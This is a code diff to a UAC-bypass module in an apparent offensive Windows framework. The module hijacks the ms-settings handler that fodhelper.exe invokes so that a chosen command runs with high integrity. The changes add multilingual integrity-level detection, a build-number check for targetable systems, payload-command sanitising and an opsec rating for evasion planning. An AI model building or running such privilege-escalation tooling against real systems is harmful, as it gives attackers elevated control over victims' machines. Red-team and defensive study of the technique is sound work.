@@ -39,6 +39,7 @@ MITRE ATT&CK: T1548.002 (Abuse Elevation Control Mechanism:
 
 from __future__ import annotations
 
+import re
 from datetime import UTC, datetime
 from typing import Any
 
@@ -56,6 +57,7 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -63,6 +65,26 @@ from winxploit.core.module_result import (
 
 _REG_KEY = r"HKCU\Software\Classes\ms-settings\Shell\Open\command"
 _DELEGATE_EXECUTE = "DelegateExecute"
+
+# Multi-locale integrity level patterns for whoami /groups output
+_HIGH_INTEGRITY = (
+    "high mandatory level",
+    "hohe verbindlichkeitsstufe",
+    "niveau obligatoire élevé",
+    "nivel obligatorio alto",
+)
+_MEDIUM_INTEGRITY = (
+    "medium mandatory level",
+    "mittlere verbindlichkeitsstufe",
+    "niveau obligatoire moyen",
+    "nivel obligatorio medio",
+)
+_SYSTEM_INTEGRITY = (
+    "system mandatory level",
+    "systemverbindlichkeitsstufe",
+    "niveau obligatoire système",
+    "nivel obligatorio del sistema",
+)
 
 
 class FodhelperBypass(BaseModule):
@@ -87,7 +109,7 @@ class FodhelperBypass(BaseModule):
     target_os = ["Windows 10", "Windows 11"]
     required_privileges: list[str] = []
     required_access = RequiredAccess.LOCAL_SHELL
-    opsec_rating = OpsecRating.LOW
+    opsec_rating = OpsecRating.MEDIUM
     opsec_artifacts = [
         "Registry key creation under HKCU\\Software\\Classes\\ms-settings",
         "Process creation (fodhelper.exe, payload)",
@@ -130,6 +152,22 @@ class FodhelperBypass(BaseModule):
             if not checks_passed:
                 return CheckResult.not_vulnerable(details=details)
 
+            # Check for Windows 11 22H2+ (build >= 22621) where fodhelper
+            # ms-settings handler hijack was patched.
+            stdout, _, rc = await self._exec(
+                session,
+                'reg query "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion" '
+                '/v CurrentBuildNumber',
+            )
+            if rc == 0 and stdout:
+                match = re.search(r"CurrentBuildNumber\s+REG_SZ\s+(\d+)", stdout)
+                if match:
+                    build = int(match.group(1))
+                    if build >= 22621:
+                        return CheckResult.not_vulnerable(
+                            details="fodhelper patched in Windows 11 22H2+"
+                        )
+
             return CheckResult.likely_vulnerable(
                 confidence=0.95,
                 details=details,
@@ -149,7 +187,7 @@ class FodhelperBypass(BaseModule):
         output_lines.append("=" * 70)
         output_lines.append("")
 
-        command = self.get_option("COMMAND")
+        command = sanitize_command_arg(self.get_option("COMMAND"))
 
         try:
             # Pre-flight
@@ -297,11 +335,11 @@ class FodhelperBypass(BaseModule):
         # Check 2: Current integrity level is Medium (UAC not already bypassed)
         integrity = "Unknown"
         lower = stdout.lower()
-        if "high mandatory level" in lower:
+        if any(kw in lower for kw in _HIGH_INTEGRITY):
             return False, "Already running with High integrity -- UAC bypass not needed"
-        if "system mandatory level" in lower:
+        if any(kw in lower for kw in _SYSTEM_INTEGRITY):
             return False, "Already running as SYSTEM -- UAC bypass not needed"
-        if "medium mandatory level" in lower:
+        if any(kw in lower for kw in _MEDIUM_INTEGRITY):
             integrity = "Medium"
 
         # Check 3: UAC consent level
@@ -312,7 +350,6 @@ class FodhelperBypass(BaseModule):
         )
         consent_level = -1
         if rc == 0 and stdout:
-            import re
             match = re.search(r"ConsentPromptBehaviorAdmin\s+REG_DWORD\s+0x(\w+)", stdout)
             if match:
                 consent_level = int(match.group(1), 16)
@@ -330,7 +367,6 @@ class FodhelperBypass(BaseModule):
         )
         os_name = ""
         if rc == 0 and stdout:
-            import re
             match = re.search(r"ProductName\s+REG_SZ\s+(.+)", stdout)
             if match:
                 os_name = match.group(1).strip()
